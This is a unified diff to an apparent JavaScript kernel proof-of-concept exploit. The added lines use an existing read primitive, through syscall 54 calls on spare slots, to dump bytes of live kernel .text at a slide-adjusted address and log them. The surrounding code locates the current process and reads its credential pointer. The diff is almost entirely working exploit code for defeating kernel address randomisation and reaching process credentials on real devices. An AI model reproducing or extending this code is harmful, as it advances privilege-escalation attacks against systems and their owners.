@@ -926,6 +926,9 @@ function poc_run() {
         const np = new Uint8Array(P730_SZ); np.set(cur, 0);
         p730PutU64(np, q.slotOffs[36], BigInt.asUintN(64, q.curProc + 0x40n - 0xbcn));
         p730PutU64(np, q.slotOffs[37], BigInt.asUintN(64, q.curProc + 0x44n - 0xbcn));
+        // kdump proof: read 8 bytes of live kernel .text at RET1 (unslid+slide) via spare slots 38/39.
+        p730PutU64(np, q.slotOffs[38], BigInt.asUintN(64, P730_SIG.RET1 + q.slide + 0n - 0xbcn));
+        p730PutU64(np, q.slotOffs[39], BigInt.asUintN(64, P730_SIG.RET1 + q.slide + 4n - 0xbcn));
         write_buffer(q.srcBuf, np);
       } catch (e) {}
       p730PushSrc(q, calls, q.srcBuf, 'jc');
@@ -935,6 +938,8 @@ function poc_run() {
       calls.push(p730S(240, [q.sleep50, 0], 'jcSleep'));
       calls.push(p730S(54, [q.hitFd + 36, 0x4004a101, q.out1], 'jcLo'));
       calls.push(p730S(54, [q.hitFd + 37, 0x4004a101, q.out2], 'jcHi'));
+      calls.push(p730S(54, [q.hitFd + 38, 0x4004a101, q.out3], 'ktLo'));
+      calls.push(p730S(54, [q.hitFd + 39, 0x4004a101, q.out4], 'ktHi'));
     } else if (q.phase === 'jit_read') {
       try {
         const cur = read_buffer(q.srcBuf, P730_SZ);
@@ -1688,6 +1693,12 @@ function poc_done() {
       q.liveCredOk = (lo >= 0 && hi >= 0 && lc >= 0xffff800000000000n && lc < 0xffffffffffffffffn && (lc & 7n) === 0n);
       q.phase = q.liveCredOk ? 'jit_read' : 'verify';
       p730Sync('P730J0', `proc=0x${q.curProc.toString(16)}|pucredAt=0x${BigInt.asUintN(64, q.curProc + 0x40n).toString(16)}|liveCred=0x${lc.toString(16)}|oldCred=0x${q.cred.toString(16)}|same=${(lc === q.cred && lc !== 0n) ? 1 : 0}|rd=${rv('jcLo')},${rv('jcHi')}|ok=${q.liveCredOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
+      // kdump proof: live kernel .text bytes at RET1, LE-u32 lo/hi (compare vs static 14.22 kernel.elf).
+      let ktLo = -1, ktHi = -1;
+      try { const b = read_memory(q.out3, 4, 'P730KTL'); ktLo = p730U32(b, 0); } catch (e) {}
+      try { const b = read_memory(q.out4, 4, 'P730KTH'); ktHi = p730U32(b, 0); } catch (e) {}
+      const khx = (x) => (x >>> 0).toString(16).padStart(8, '0');
+      p730Sync('P730KTEXT', `addr=0x${(P730_SIG.RET1 + q.slide).toString(16)}|lo=0x${khx(ktLo)}|hi=0x${khx(ktHi)}|rdLo=${rv('ktLo')}|rdHi=${rv('ktHi')}|slide=0x${q.slide.toString(16)}`);
       return false;
     }
     if (ph === 'jit_read') {
